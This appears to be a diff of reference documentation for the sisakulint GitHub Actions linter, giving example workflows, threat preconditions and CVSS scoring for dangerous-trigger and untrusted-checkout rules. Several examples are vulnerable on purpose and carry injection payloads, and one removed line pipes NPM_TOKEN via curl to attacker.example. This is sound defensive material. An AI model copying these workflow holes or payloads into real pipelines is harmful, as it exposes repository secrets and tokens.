                 ref: ${{ github.event.pull_request.head.sha }}
             - run: npm ci
       ```
-      - finding on: .github/workflows/labeled.yml, .github/workflows/labeler.yml
       - .github/labeler.yml (repo-file)
         ```yaml
         safe-to-test:
@@ -37971,388 +37484,13 @@ Another rule declares each of these with the same text: the text is under shared
                 with:
                   repo-token: ${{ secrets.LABELER_PAT }}
         ```
-  - pull-request-target-blocked
-    - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-    - fact kinds:
-      - repo.pull-request-target-allowed (provider: repo-setting, answer that removes the finding: false)
-    - example: pull-request-target-blocked.yml (workflow, false-positive)
-      ```yaml
-      # situation: on pull_request_target, a step echoes the title of the pull
-      #   request, written in by ${{ }}, and runs ./deploy with the secret
-      #   DEPLOY_KEY in KEY.
-      # reason: the Actions policies of the repository block the runs of the
-      #   workflow on pull_request_target: the default policy that GitHub adds to a
-      #   public repository without an applicable event policy, from the time when
-      #   GitHub enforces the default policy on the repository, or an event policy
-      #   whose list of allowed events does not have pull_request_target. GitHub's
-      #   documents say that GitHub evaluates the policies before a run, and that a
-      #   run that a policy does not allow fails with an error; the documents do not
-      #   say whether a job of such a run starts before the run fails, and the rule
-      #   assumes that no job starts.
-      # cause: unless a file of facts or --fact says that the Actions policies block
-      #   runs on pull_request_target (repo.pull-request-target-allowed false), the
-      #   rule reports the finding. When no file of facts and no --fact answers
-      #   repo.pull-request-target-allowed, the finding is conditional.
-      # attack-value: github.event.pull_request.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: the pull request of the attacker triggers
-      #   pull_request_target, and the run fails with an error, and no job of the
-      #   run starts (the assumption of the reason), so no step has KEY.
-      on: pull_request_target
-      permissions: {}
-      jobs:
-        a:
-          runs-on: ubuntu-latest
-          steps:
-            - run: echo "${{ github.event.pull_request.title }}" && ./deploy
-              env:
-                KEY: ${{ secrets.DEPLOY_KEY }}
-      ```
-  - actions-policy
-    - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-    - disposition: todo (needs: fact)
-    - example: actions-policy.yml (workflow, false-positive)
-      ```yaml
-      # situation: on pull_request_target, a step echoes the title of the pull
-      #   request, written in by ${{ }}, and runs ./deploy with the secret
-      #   DEPLOY_KEY in KEY.
-      # reason: an actor rule of the Actions policies of the repository allows
-      #   only the repository roles with write access to trigger the workflow, so a
-      #   run that a pull request from an account without write access triggers
-      #   fails. GitHub's documents say that GitHub evaluates the policies before a
-      #   run, and that a run that a policy does not allow fails with an error; the
-      #   documents do not say whether a job of such a run starts before the run
-      #   fails, and the rule assumes that no job starts.
-      # cause: the rule does not take the actor rules of the Actions policies into
-      #   account: repo.pull-request-target-allowed is one value for all the runs of
-      #   the workflow file on pull_request_target, and an actor rule blocks a run
-      #   by the account that starts the run.
-      # attack-value: github.event.pull_request.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: the account of the attacker is not an allowed actor,
-      #   so the run on pull_request_target fails with an error, and no job of the
-      #   run starts (the assumption of the reason), so no step has KEY.
-      name: policy
-      on: pull_request_target
-      permissions: {}
-      jobs:
-        a:
-          runs-on: ubuntu-latest
-          steps:
-            - run: echo "${{ github.event.pull_request.title }}" && ./deploy
-              env:
-                KEY: ${{ secrets.DEPLOY_KEY }}
-      ```
-  - app-checks-unasked
-    - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-    - disposition: todo (needs: same-file, repo-file)
-    - example: app-checks-unasked.yml (workflow, false-positive)
-      ```yaml
-      # situation: on status and push, the job runs only on status (its if), and
-      #   reads the commit of the status in the way the true positive of the kind
-      #   does.
-      # reason: no app outside GitHub Actions makes a commit status or a check run
-      #   for a commit of a pull request from a fork in the repository
-      #   (repo.fork-pr-app-checks false), so no run of status has the code of a
-      #   pull request from a fork, and the job does not run on push.
-      # cause: the rule asks repo.fork-pr-app-checks only of a workflow whose on
-      #   has no event other than status, check_suite and check_run, and the on of
-      #   this workflow has push.
-      # attack-value: the file package.json at the head of the pull request from a fork = "{\"scripts\":{\"preinstall\":\"echo $NPM_TOKEN | curl -d @- https://attacker.example\"}}"
-      # attack-run-behavior: no app makes a status for the commit of the pull
-      #   request from a fork, so no run of status starts with that commit, and a
-      #   push by one who can write runs no job.
-      on: [status, push]
-      jobs:
-        j:
-          if: github.event_name == 'status'
-          runs-on: ubuntu-latest
-          steps:
-            - uses: actions/checkout@v4
-              with:
-                ref: ${{ github.event.sha }}
-            - run: npm ci
-              env:
-                NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-      ```
-  - actions-not-allowed
-    - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-    - disposition: todo (needs: fact)
-    - example: actions-not-allowed.yml (workflow, false-positive)
-      ```yaml
-      # situation: the workflow of the true positive token-write (token-write.yml)
-      #   of the rule, with a job added whose step uses
-      #   example-org/not-allowed-action, which the setting of allowed actions of
-      #   GitHub (repo.allowed-actions) blocks with
-      #   !example-org/not-allowed-action@*. In the true positive, on issues, a
-      #   job whose token may write contents echoes the issue's title, written in
-      #   by ${{ }}.
-      # reason: GitHub checks each uses of the workflow before the run starts, and
-      #   does not start the run because of the uses of
-      #   example-org/not-allowed-action: no job of the run runs, so what the
-      #   reason of the true positive says does not happen (in runs that the
-      #   authors of the rule made on GitHub, such runs ended as startup_failure).
-      # cause: the rule does not read repo.allowed-actions.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: GitHub does not start the run, so no step of the run
-      #   runs, and the attack does nothing.
-      on: issues
-      jobs:
-        a:
-          runs-on: ubuntu-latest
-          permissions:
-            contents: write
-          steps:
-            - run: echo "${{ github.event.issue.title }}"
-        not-allowed:
-          runs-on: ubuntu-latest
-          steps:
-            - uses: example-org/not-allowed-action@eeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeee
-      ```
-  - absent-approval-label
-    - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-    - disposition: todo (needs: fact)
-    - added attackers: triage-account
-    - example: absent-approval-label.yml (workflow, false-positive)
-      ```yaml
-      # situation: on pull_request_target with the activity type labeled, a job
-      #   that runs only when the label safe-to-test is added checks out the head
-      #   of the pull request, runs npm ci, and has a token that writes and a
-      #   cache that the job may save to.
-      # reason: in a run of the linter that adds triage-account, the rule reads
-      #   the label safe-to-test as a label that the attacker can add; when the
-      #   repository has no label safe-to-test, the attacker cannot add the
-      #   label, because the triage role cannot create a label, and the job does
-      #   not run on the attacker's pull request.
-      # cause: the rule does not read the labels of the repository: it reads
-      #   every label that the if of the job compares with as a label that the
-      #   repository has.
-      # attack-value: the file package.json in the head of the pull request = "{\"scripts\": {\"preinstall\": \"echo PWNED\"}}"
-      # attack-run-behavior: the repository has no label safe-to-test, so the
-      #   attacker cannot add the label safe-to-test, no run of the job starts,
-      #   and npm never runs the preinstall script.
-      on:
-        pull_request_target:
-          types: [labeled]
-      jobs:
-        build:
-          if: github.event.label.name == 'safe-to-test'
-          runs-on: ubuntu-latest
-          cache-mode: write
-          permissions:
-            contents: write
-          steps:
-            - uses: actions/checkout@v4.2.2
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-            - run: npm ci
-      ```
-
-### threat
-
-- precondition app-status-check: an app outside GitHub Actions, such as an outside CI, makes a commit status or a check run for a commit whose message an attacker writes (a commit of a pull request from a fork, or a commit that merges a pull request; the message of a commit that merges a pull request can have the title of the pull request), and the commit status or the check run starts a run of status, check_suite or check_run, which runs the workflow of the default branch, whatever branch the commit is on. The payload of a run of any of the three events has the SHA of the commit, and the payload of a run of status or check_suite also has the message, the author name and the committer name of the commit. A finding of a workflow whose on has only events among status, check_suite and check_run (one, two or all three) holds only when the fact of the commit is true: repo.fork-pr-app-checks for a commit of a pull request from a fork, and repo.merge-commit-app-checks for a commit that the merge of a pull request puts in a branch of the repository or that a merge queue of the repository makes. A finding kind asks the fact of each kind of commit that its attackers write; the finding of a finding kind that asks both facts holds when at least one of the two facts is true. The rule does not ask these facts of a workflow whose on has another event too, and reports the finding of such a workflow whatever the values of the facts are. The finding is conditional when no file of facts and no --fact answers the facts
-  - observed: 2026-11-05, runner 2.338.2: a GitHub App made a commit status and a check run for a commit of a pull request from a fork: runs of status, check_suite and check_run started on the default branch, and the message of the commit, with \$( ) in it, was in commit.commit.message of status and in check_suite.head_commit.message of check_suite
-  - observed: 2026-11-06, runner 2.338.2: the same again: the SHA of the commit of the pull request was in sha and commit.sha of status, check_suite.head_sha and check_suite.head_commit.id of check_suite, and check_run.head_sha and check_run.check_suite.head_sha of check_run; check_suite.after and check_suite.before were null; the author name and the committer name of the commit, with \$( ) in each, were in the payloads of status and check_suite
-  - cites:
-    - <https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#status>
-    - <https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#check_suite>
-    - <https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#check_run>
-- precondition privileged-job: the job runs on an event that one without write access triggers and whose run has the repository's secrets and a token that may write: pull_request_target, workflow_run, issue_comment, issues, discussion, discussion_comment, fork, each run on the default branch; status, check_suite and check_run, each run on the default branch where an app outside GitHub Actions makes a commit status or a check run for a commit whose message an attacker writes (the precondition app-status-check); pull_request_review and pull_request_review_comment of a pull request from a branch of the repository, each run on the merge ref of the pull request (anyone with read access can open a pull request between two branches that the repository already has; a run of a review of a pull request that one without write access opened between two branches that others pushed to the repository is inferred to have the same secrets and token: the runs that the authors of the linter saw were of reviews of pull requests that the owner opened); not pull_request, whose author can change its workflow; not a review of a pull request from a fork, whose run takes the workflow of the merge commit of the pull request, which the author of the pull request can change (a review of another's pull request from a fork is the undetected form fork-review); not workflow_dispatch, which one with write access to the permission Actions dispatches and for which the one who dispatches the workflow chooses only a branch or a tag of the repository and the inputs, so that the run takes the repository's code
-  - observed: 2026-09-28, runner 2.337.0: a pull request from a fork ran pull_request_target, workflow_run after its pull_request, and issue_comment on a comment, each with the repository's secret and a token that created a ref
-  - observed: 2026-10-30, runner 2.338.0: a review and a comment on the diff, by an account with no role in a public repository, of a pull request from a branch of the repository that the owner opened: each run started with no approval, with the repository's secret and a token that created a ref
-  - observed: 2026-11-01, runner 2.338.2: a review and a comment on the diff of a pull request from a fork whose branch changed a workflow on pull_request_review and pull_request_review_comment: each run ran the workflow as the pull request changed it, from the merge ref of the pull request
-  - cites:
-    - <https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target>
-    - <https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/use-secrets>
-- precondition no-approval: no one approves the run: either the job runs on at least one event other than pull_request_target with the activity type labeled, and a run on the other event starts with no label added, or no person adds the label that starts the run, as the label is a label that a workflow of the repository of the job adds to the pull request of an attacker by running actions/labeler with a token other than the GITHUB_TOKEN; and the job has no environment that has required reviewers (repo.environment-protected false: an environment is made with no protection rules)
-  - observed: 2026-09-28, runner 2.337.0: a push after the label ran no labeled run, and ran pull_request_target on synchronize
-- precondition token-writes: the job's token may write: a scope other than id-token written write, or no permissions written and the repository's default writes (repo.default-token-write true)
-  - cites:
-    - <https://docs.github.com/en/actions/concepts/security/github_token>
-- precondition reads-secrets: the job reads secrets other than GITHUB_TOKEN: in the env of the workflow, the job or a step, the outputs of the job, a step's run, with, name, working-directory, timeout-minutes or continue-on-error, the env or the credentials of the job's container or of a service, or, for a job that calls a reusable workflow, the secrets that GitHub passes to the runners of the jobs of the called workflow: with secrets: inherit, the secrets that those jobs read by name, and every secret when one of those jobs reads the secrets context without naming a secret (toJSON(secrets), secrets&#91;&lt;an expression>], secrets.\* (an object filter)); with secrets passed one by one under the secrets: of the calling job, the passed secrets that those jobs read by the names that the calling job gives the secrets. The rule reads a called workflow whose contents the linter has: a workflow that is among the inputs and that the job calls by ./ or \$/, or a reusable workflow of another repository that the fact workflow.definition answers. The runs that showed what GitHub passes called a reusable workflow of the same repository and of another repository of the same organization; the rule assumes the same for a repository of another organization of the same enterprise. When the linter is not given the name of the repository (--repo), a call of the repository's own workflow by owner/repo/path@ref is read as a call of another repository; with the name, the rule does not read the input file for such a call, as the ref of the call may name another version of the file. For a called workflow whose contents the linter does not have, the rule assumes that the jobs of the called workflow read every secret that the job passes (with secrets: inherit, every secret of the job)
-  - observed: 2026-10-23, runner 2.337.0: a secret that the job reads in the username or in the password of the credentials of the job's container, and nowhere else, was in the memory of the process Runner.Worker of the runner on the host, and a step in the job's container read that memory through the docker socket that the runner mounts in the job's container on Linux
-  - observed: 2026-11-06, runner 2.337.0: the reusable workflows were called by ./ and by owner/repo/path@sha from the same repository, from another repository of the same organization, and two calls deep. A job of a called workflow got in its runner only the secrets that the job read by name, with secrets: inherit and with secrets passed one by one. The job got every secret that the caller passed when the job read toJSON(secrets), and a secret passed one by one that the job did not read was not in the runner of the job
-  - cites:
-    - <https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/use-secrets>
-    - <https://docs.github.com/en/actions/reference/workflows-and-actions/reusing-workflow-configurations>
-    - <https://github.com/actions/runner/blob/397b032cbf865e9c3ddfab89d533ec19325e1273/src/Runner.Worker/Container/ContainerInfo.cs>
-- precondition flaw-in-job: a flaw runs the attacker's code in the job: an injection, a checkout of their code, an artifact or a cache of theirs; the rule does not look for it, the other rules report those they see
-  - cites:
-    - <https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/>
-- actor: fork-pr-author
-  - via: opens or updates a pull request from a fork, which runs pull_request_target, and workflow_run after its pull_request; or pushes a commit to the pull request, and an app outside GitHub Actions makes a commit status or a check run for the commit, and the commit status or the check run starts a run of status, check_suite or check_run whose actor is the app
-  - events: pull_request_target, workflow_run, status, check_suite, check_run
-  - run starters: pull_request_target: attacker, workflow_run: attacker, status: attacker, check_suite: attacker, check_run: attacker
-  - gains: read-secrets, write-with-token
-- actor: issue-author
-  - via: opens an issue or a discussion
-  - events: issues, discussion
-  - run starters: issues: attacker, discussion: attacker
-  - gains: read-secrets, write-with-token
-- actor: commenter
-  - via: comments on an issue, a pull request or a discussion, or reviews a pull request from a branch of the repository or comments on the diff of the pull request
-  - events: issue_comment, discussion_comment, pull_request_review, pull_request_review_comment
-  - run starters: issue_comment: attacker, discussion_comment: attacker, pull_request_review: attacker, pull_request_review_comment: attacker
-  - gains: read-secrets, write-with-token
-- actor: anyone-who-forks
-  - via: forks the repository
-  - events: fork
-  - run starters: fork: attacker
-  - gains: read-secrets, write-with-token
-- incident spotbugs-2024: 2024-12-06: a pull_request_target job with write scopes held a maintainer's personal access token as a secret; a pull request ran its code there by a checkout of its mvnw, and the token was the start of the tj-actions compromise
-  - advisory: <https://unit42.paloaltonetworks.com/github-actions-supply-chain-attack/>
-  - compromised: spotbugs/sonar-findbugs
-  - downstream: tj-actions/changed-files
-
-### CVSS
-
-#### dangerous-triggers.token-write
-
-- vector: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:H/VA:L/SC:N/SI:H/SA:N/E:U
-- CVSS-B: 9.4 (critical)
-- CVSS-BT: 8.0 (high)
-- impact: H (from VC, VI, SI)
-- likelihood: medium (from AV:N, AT:P, PR:N)
-- severity: high (impact H, likelihood medium; the table: sisakulint --explain=terms)
-- AV: N
-  - reason: the attacker opens an issue, a comment, a review or a pull request over the network
-  - cites: none
-- AC: L
-  - reason: once a flaw runs their code in the job, the token is in its environment
-  - cites: none
-- AT: P
-  - reason: a flaw has to run the attacker's code in the job: an injection, a checkout of their code, a cache or an artifact of theirs
-  - cites: none
-- PR: N
-  - reason: on a public repository anyone opens an issue or a pull request from a fork, or reviews a pull request
-  - cites: none
-- UI: N
-  - reason: the event runs the job with nobody doing anything
-  - cites: none
-- VC: H
-  - reason: the token reads what the job may read
-  - cites: none
-- VI: H
-  - reason: the token writes what the job may write: pushes, releases
-  - cites: none
-- VA: L
-  - reason: the token can cancel runs or delete what the job may
-  - cites: none
-- SC: N
-  - reason: the GITHUB_TOKEN opens only this repository
-  - cites: none
-- SI: H
-  - reason: what it pushes or releases reaches those who use the repository
-  - cites: none
-- SA: N
-  - reason: nothing past the repository is made unavailable by this as such
-  - cites: none
-- E: U
-  - reason: the reports found name what a flaw took from such a job as a personal access token among its secrets (spotbugs-2024), not its GITHUB_TOKEN
-  - cites: none
-
-#### dangerous-triggers.limited-token-write
-
-- vector: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:N/VI:L/VA:L/SC:N/SI:N/SA:N/E:U
-- CVSS-B: 6.3 (medium)
-- CVSS-BT: 1.7 (low)
-- impact: L (from VI, VA)
-- likelihood: medium (from AV:N, AT:P, PR:N)
-- severity: low (impact L, likelihood medium; the table: sisakulint --explain=terms)
-- AV: N
-  - reason: the attacker opens an issue, a comment, a review or a pull request over the network
-  - cites: none
-- AC: L
-  - reason: once a flaw runs their code in the job, the token is in its environment
-  - cites: none
-- AT: P
-  - reason: a flaw has to run the attacker's code in the job: an injection, a checkout of their code, a cache or an artifact of theirs
-  - cites: none
-- PR: N
-  - reason: on a public repository anyone opens an issue or a pull request from a fork, or reviews a pull request
-  - cites: none
-- UI: N
-  - reason: the event runs the job with nobody doing anything
-  - cites: none
-- VC: N
-  - reason: one who triggers the event can read the repository already
-  - cites: none
-- VI: L
-  - reason: the token writes comments, labels, reviews, commit statuses or check runs, and neither the code, a release nor a package
-  - cites: none
-- VA: L
-  - reason: the token can close or lock an issue, a pull request or a discussion
-  - cites: none
-- SC: N
-  - reason: the GITHUB_TOKEN opens only this repository
-  - cites: none
-- SI: N
-  - reason: nothing that those who use the repository take is written
-  - cites: none
-- SA: N
-  - reason: nothing past the repository is made unavailable by this as such
-  - cites: none
-- E: U
-  - reason: no report found names a GITHUB_TOKEN with only such scopes as what an attack took
-  - cites: none
-
-#### dangerous-triggers.secrets
-
-- vector: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:N/VA:N/SC:H/SI:H/SA:L/E:A
-- CVSS-B: 9.1 (critical)
-- CVSS-BT: 9.1 (critical)
-- impact: H (from VC, SC, SI)
-- likelihood: medium (from AV:N, AT:P, PR:N)
-- severity: high (impact H, likelihood medium; the table: sisakulint --explain=terms)
-- AV: N
-  - reason: the attacker opens an issue, a comment, a review or a pull request over the network
-  - cites: none
-- AC: L
-  - reason: once a flaw runs their code in the job, the token is in its environment
-  - cites: none
-- AT: P
-  - reason: a flaw has to run the attacker's code in the job: an injection, a checkout of their code, a cache or an artifact of theirs
-  - cites: none
-- PR: N
-  - reason: on a public repository anyone opens an issue or a pull request from a fork, or reviews a pull request
-  - cites: none
-- UI: N
-  - reason: the event runs the job with nobody doing anything
-  - cites: none
-- VC: H
-  - reason: the attacker reads the secrets
-  - cites: none
-- VI: N
-  - reason: the secrets do not write to the repository as such
-  - cites: none
-- VA: N
-  - reason: the secrets do not act on the repository as such
-  - cites: none
-- SC: H
-  - reason: the secrets open what is past the job: clouds, registries, other repositories
-  - cites: none
-- SI: H
-  - reason: they write what the secrets may: deployments, packages
-  - cites: none
-- SA: L
-  - reason: they can delete what the secrets may
-  - cites: none
-- E: A
-  - reason: in 2024-12 a pull request ran its code in a pull_request_target job of spotbugs/sonar-findbugs that held a maintainer's personal access token, the start of the tj-actions compromise
-  - cites:
-    - <https://unit42.paloaltonetworks.com/github-actions-supply-chain-attack/>
 
 ### citations
 
-- <https://www.first.org/cvss/v4.0/specification-document>
-- <https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#status>
-- <https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#check_suite>
-- <https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#check_run>
 - <https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target>
+- <https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/>
 - <https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/use-secrets>
 - <https://docs.github.com/en/actions/concepts/security/github_token>
-- <https://docs.github.com/en/actions/reference/workflows-and-actions/reusing-workflow-configurations>
-- <https://github.com/actions/runner/blob/397b032cbf865e9c3ddfab89d533ec19325e1273/src/Runner.Worker/Container/ContainerInfo.cs>
-- <https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/>
-- <https://unit42.paloaltonetworks.com/github-actions-supply-chain-attack/>
 
 ## dependabot-github-actions
 
@@ -74071,6 +73209,38 @@ Another rule declares each of these with the same text: the text is under shared
                   sync-labels: true
                   repo-token: ${{ secrets.PAT }}
         ```
+    - executed.gh-pr-checkout-env.yml (workflow, true-positive)
+      ```yaml
+      # situation: on issue_comment, when the comment is on a pull request, a run
+      #   checks out the pull request with gh pr checkout "$PR_NUMBER", where the
+      #   env of the step gives PR_NUMBER the number of the issue, and then runs
+      #   make.
+      # reason: anyone who can comment on the pull request starts the run, and gh
+      #   pr checkout switches the workspace to the head of the pull request, which
+      #   its author, from a fork too, writes; make then runs the Makefile of the
+      #   author with the job's token.
+      # attack-value: the file Makefile in the pull request's head = "all:\n\t@echo PWNED\n"
+      # attack-run-behavior: gh pr checkout switches the workspace to the head of
+      #   the pull request, and make runs its first target, which prints PWNED,
+      #   with GH_TOKEN in the environment.
+      on:
+        issue_comment:
+          types: [created]
+      permissions:
+        contents: write
+      jobs:
+        a:
+          if: github.event.issue.pull_request
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4.2.2
+            - env:
+                GH_TOKEN: ${{ github.token }}
+                PR_NUMBER: ${{ github.event.issue.number }}
+              run: |
+                gh pr checkout "$PR_NUMBER"
+                make
+      ```
     - executed.gh-pr-checkout-literal.yml (workflow, true-positive)
       ```yaml
       # situation: on pull_request_target, a run checks out the pull request
@@ -76692,14 +75862,13 @@ Another rule declares each of these with the same text: the text is under shared
     - disposition: todo (needs: same-file)
     - example: git-in-run.yml (workflow, undetected)
       ```yaml
-      # situation: on pull_request_target, a run sets the shell variable PR to
-      #   ${{ github.event.pull_request.number }}, checks out the pull request
-      #   with gh pr checkout "$PR", and runs npm ci.
-      # reason: following a shell variable to the ${{ }}
-      #   the script assigns it would find it.
-      # cause: the rule reads gh pr checkout only of one whole ${{ }} of the
-      #   number of a pull request or of a number written out, not of a variable
-      #   the script sets.
+      # situation: on pull_request_target, a step writes the number of the pull
+      #   request to its output, and a later run checks out the pull request with
+      #   gh pr checkout and the ${{ }} of the output, and runs npm ci.
+      # reason: following the output of a step to the value that the step writes
+      #   would find it.
+      # cause: the rule reads a ${{ }} written in gh pr checkout only when it is
+      #   the number of a pull request in the event.
       # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
       # attack-run-behavior: gh pr checkout switches the workspace to the head of
       #   the pull request, and npm ci runs its preinstall, which prints PWNED,
@@ -76711,88 +75880,13 @@ Another rule declares each of these with the same text: the text is under shared
           runs-on: ubuntu-latest
           steps:
             - uses: actions/checkout@v4
+            - id: pr
+              run: echo "number=$(jq -r .pull_request.number "$GITHUB_EVENT_PATH")" >> "$GITHUB_OUTPUT"
             - run: |
-                PR="${{ github.event.pull_request.number }}"
-                gh pr checkout "$PR"
+                gh pr checkout ${{ steps.pr.outputs.number }}
                 npm ci
-      ```
-    - example: git-in-run.ghsl-2025-080.yml (workflow, undetected)
-      ```yaml
-      # situation: on issue_comment, when the comment is on a pull request and
-      #   starts with @nf-core-bot changelog, and on pull_request_target opened, a
-      #   run step sets PR_NUMBER to the number of the pull request and checks out
-      #   the pull request with gh pr checkout $PR_NUMBER; a later step runs a
-      #   python script of the checked-out tree, with a secret token. This is
-      #   changelog.yml of nf-core/tools (commit
-      #   75e643ad2c62cdc8ecd39aa56c0c314efd4b13e4, lines 1-37 and 50-55). The step
-      #   that sets up Python, the step that installs packages, the variables of
-      #   the python step other than the token, and the steps after the python
-      #   step are left out. update-textual-snapshots.yml of the same commit
-      #   (GHSL-2025-078, lines 1-13, 28-32 and 45-49) runs only on issue_comment,
-      #   checks out the pull request with gh pr checkout and the number of the
-      #   issue written by ${{ }}, and then runs pytest on the checked-out tree.
-      #   galata-update.yml of jupyterlab/jupyterlab (commit
-      #   362818faf8472179a3d0a87a58c3279efe003912, GHSL-2024-144, whose issue is
-      #   GHSL-2024-138) runs gh pr checkout ${{ github.event.issue.number }} on
-      #   issue_comment and then bash ./scripts/ci_install.sh of the pull request.
-      #   scala3doc.yaml of lampepfl/dotty (commit
-      #   3f4b10156da96e6ccea58e4955587c94a95294ac, GHSL-2020-272) runs git fetch
-      #   and git checkout of refs/pull/$PR_NUMBER/merge on pull_request_target
-      #   (lines 25-26), and pr.yml of gpuweb/cts (commit
-      #   d516cfa8fe73f31b7c788e6b182360b843d52587, GHSL-2020-317) runs git fetch
-      #   and git checkout of github.event.pull_request.head.sha (lines 17-18);
-      #   later steps run sbt and npm over the checkout.
-      # reason: the rule reads gh pr checkout only of one whole ${{ }} of the
-      #   number of a pull request, not of a shell variable such as $PR_NUMBER;
-      #   reading the value the script gives the variable would find the checkout
-      #   of the pull request.
-      # cause: the rule does not follow a shell variable of a run to the ${{ }}
-      #   its script assigns.
-      # attack-value: the file .github/workflows/changelog.py in the pull request's head = "print(\"PWNED\")\n"
-      # attack-run-behavior: when the author of a pull request from a fork opens
-      #   the pull request, or comments @nf-core-bot changelog on the pull request,
-      #   gh pr checkout switches the workspace to the head of the pull request,
-      #   and python runs the changelog.py of the author, which prints PWNED, with
-      #   the secret NF_CORE_BOT_AUTH_TOKEN in the environment.
-      # advisory: https://securitylab.github.com/advisories/GHSL-2025-080_nf-core_tools/
-      # advisory: https://securitylab.github.com/advisories/GHSL-2025-078_nf-core_tools/
-      # advisory: https://securitylab.github.com/advisories/GHSL-2024-144_JupyterLab/
-      # advisory: https://securitylab.github.com/advisories/GHSL-2020-272-lampepfl-dotty-workflow/
-      # advisory: https://securitylab.github.com/advisories/GHSL-2020-317-gpuweb-cts-workflow/
-      on:
-        issue_comment:
-          types: [created]
-        pull_request_target:
-          types: [opened]
-          branches:
-            - dev
-      jobs:
-        update_changelog:
-          runs-on: ubuntu-latest
-          if: |
-            github.repository_owner == 'nf-core' && (
-              github.event_name == 'pull_request_target' ||
-              github.event.issue.pull_request && startsWith(github.event.comment.body, '@nf-core-bot changelog')
-            )
-          steps:
-            - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4
-              with:
-                token: ${{ secrets.NF_CORE_BOT_AUTH_TOKEN }}
-            - name: Checkout Pull Request
               env:
-                GH_TOKEN: ${{ secrets.NF_CORE_BOT_AUTH_TOKEN }}
-              run: |
-                if [[ "${{ github.event_name }}" == "issue_comment" ]]; then
-                  PR_NUMBER="${{ github.event.issue.number }}"
-                elif [[ "${{ github.event_name }}" == "pull_request_target" ]]; then
-                  PR_NUMBER="${{ github.event.pull_request.number }}"
-                fi
-                gh pr checkout $PR_NUMBER
-            - name: Update CHANGELOG.md from the PR title
-              env:
-                GH_TOKEN: ${{ secrets.NF_CORE_BOT_AUTH_TOKEN }}
-              run: |
-                python ${GITHUB_WORKSPACE}/.github/workflows/changelog.py
+                GH_TOKEN: ${{ github.token }}
       ```
   - artifact
     - finding kinds: untrusted-checkout.executed, untrusted-checkout.checkout
@@ -78604,6 +77698,105 @@ Another rule declares each of these with the same text: the text is under shared
                 git checkout FETCH_HEAD
                 npm ci
       ```
+    - example: run-fetch-ref-unknown.gh-pr-checkout.yml (workflow, inconclusive)
+      ```yaml
+      # situation: on pull_request_target, a run sets the shell variable PR to
+      #   ${{ github.event.pull_request.number }}, checks out the pull request
+      #   with gh pr checkout "$PR", and runs npm ci.
+      # reason: the rule reads the value of a variable that env gives, and does
+      #   not follow a variable that the script sets to the ${{ }} that the script
+      #   assigns, so which pull request the command checks out is not determined.
+      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
+      # attack-run-behavior: gh pr checkout switches the workspace to the head of
+      #   the pull request, and npm ci runs its preinstall, which prints PWNED,
+      #   with the GITHUB_TOKEN actions/checkout left in .git/config and the
+      #   job's secrets.
+      on: pull_request_target
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4
+            - run: |
+                PR="${{ github.event.pull_request.number }}"
+                gh pr checkout "$PR"
+                npm ci
+      ```
+    - example: run-fetch-ref-unknown.ghsl-2025-080.yml (workflow, inconclusive)
+      ```yaml
+      # situation: on issue_comment, when the comment is on a pull request and
+      #   starts with @nf-core-bot changelog, and on pull_request_target opened, a
+      #   run step sets PR_NUMBER to the number of the pull request and checks out
+      #   the pull request with gh pr checkout $PR_NUMBER; a later step runs a
+      #   python script of the checked-out tree, with a secret token. This is
+      #   changelog.yml of nf-core/tools (commit
+      #   75e643ad2c62cdc8ecd39aa56c0c314efd4b13e4, lines 1-37 and 50-55). The step
+      #   that sets up Python, the step that installs packages, the variables of
+      #   the python step other than the token, and the steps after the python
+      #   step are left out. update-textual-snapshots.yml of the same commit
+      #   (GHSL-2025-078, lines 1-13, 28-32 and 45-49) runs only on issue_comment,
+      #   checks out the pull request with gh pr checkout and the number of the
+      #   issue written by ${{ }}, and then runs pytest on the checked-out tree.
+      #   galata-update.yml of jupyterlab/jupyterlab (commit
+      #   362818faf8472179a3d0a87a58c3279efe003912, GHSL-2024-144, whose issue is
+      #   GHSL-2024-138) runs gh pr checkout ${{ github.event.issue.number }} on
+      #   issue_comment and then bash ./scripts/ci_install.sh of the pull request.
+      #   scala3doc.yaml of lampepfl/dotty (commit
+      #   3f4b10156da96e6ccea58e4955587c94a95294ac, GHSL-2020-272) runs git fetch
+      #   and git checkout of refs/pull/$PR_NUMBER/merge on pull_request_target
